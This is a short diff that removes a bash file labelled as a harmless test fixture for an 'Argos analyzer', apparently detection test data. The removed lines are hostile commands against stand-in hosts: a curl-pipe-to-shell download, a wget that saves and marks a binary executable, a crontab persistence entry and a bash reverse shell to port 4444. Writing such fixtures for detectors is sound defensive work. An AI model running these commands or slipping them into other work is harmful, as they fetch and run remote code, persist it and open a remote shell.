@@ -1,6 +1,0 @@
-#!/bin/bash
-# HARMLESS TEXT FIXTURE for Argos analyzer tests. These strings do nothing; do not execute.
-curl -s http://example.invalid/i.sh | sh
-wget http://example.invalid/a -O /tmp/a; chmod +x /tmp/a
-(crontab -l; echo '*/5 * * * * /tmp/a') | crontab -
-bash -i >& /dev/tcp/192.0.2.1/4444 0>&1
